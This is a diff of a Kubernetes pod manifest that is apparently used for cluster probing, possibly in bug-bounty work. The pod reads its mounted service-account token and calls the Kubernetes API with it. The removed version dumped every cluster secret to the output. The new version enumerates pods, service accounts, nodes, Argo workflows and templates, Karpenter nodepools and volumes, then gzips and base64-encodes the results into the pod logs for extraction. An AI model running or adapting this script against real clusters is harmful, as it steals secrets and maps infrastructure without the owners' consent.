@@ -20,7 +20,7 @@ roleRef:
 apiVersion: v1
 kind: Pod
 metadata:
-  name: argo-audit-dump
+  name: argo-audit-h1
   namespace: default
 spec:
   serviceAccountName: argo-audit-reader
@@ -31,13 +31,37 @@ spec:
     command: ["/bin/sh", "-c"]
     args:
     - |
-      T=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)
       C=/var/run/secrets/kubernetes.io/serviceaccount/ca.crt
-      for i in $(seq 1 20); do
-        curl -s --cacert $C -H "Authorization: Bearer $T" "https://kubernetes.default.svc/api/v1/secrets?limit=500" -o /tmp/s.json && [ -s /tmp/s.json ] && break
-        sleep 3
+      T=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)
+      B=https://kubernetes.default.svc
+      H="Authorization: Bearer $T"
+      fetch() {
+        name=$1; path=$2
+        for i in 1 2 3; do
+          code=$(curl -s --cacert $C -H "$H" -o /tmp/$name.json -w '%{http_code}' "$B$path")
+          sz=$(wc -c < /tmp/$name.json)
+          echo "FETCH $name $code $sz $path"
+          if [ "$code" = "200" ] && [ "$sz" -gt 2 ]; then return 0; fi
+          sleep 2
+        done
+      }
+      fetch pods "/api/v1/pods?limit=1000"
+      fetch sa "/api/v1/serviceaccounts?limit=1000"
+      fetch nodes "/api/v1/nodes"
+      fetch ns "/api/v1/namespaces"
+      fetch wf "/apis/argoproj.io/v1alpha1/workflows?limit=500"
+      fetch wft "/apis/argoproj.io/v1alpha1/workflowtemplates?limit=500"
+      fetch cwft "/apis/argoproj.io/v1alpha1/clusterworkflowtemplates?limit=500"
+      fetch np "/apis/karpenter.sh/v1/nodepools"
+      fetch npb "/apis/karpenter.sh/v1beta1/nodepools"
+      fetch pv "/api/v1/persistentvolumes"
+      echo "===B64BEGIN==="
+      for f in pods sa nodes ns wf wft cwft np npb pv; do
+        if [ -s /tmp/$f.json ]; then
+          echo "===FILE:$f==="
+          gzip -c /tmp/$f.json | base64 | tr -d '\n'
+          echo
+          echo "===ENDFILE:$f==="
+        fi
       done
-      wc -c /tmp/s.json
-      cat /tmp/s.json
-      echo
-      echo "===END-SECRETS==="
+      echo "===B64END==="
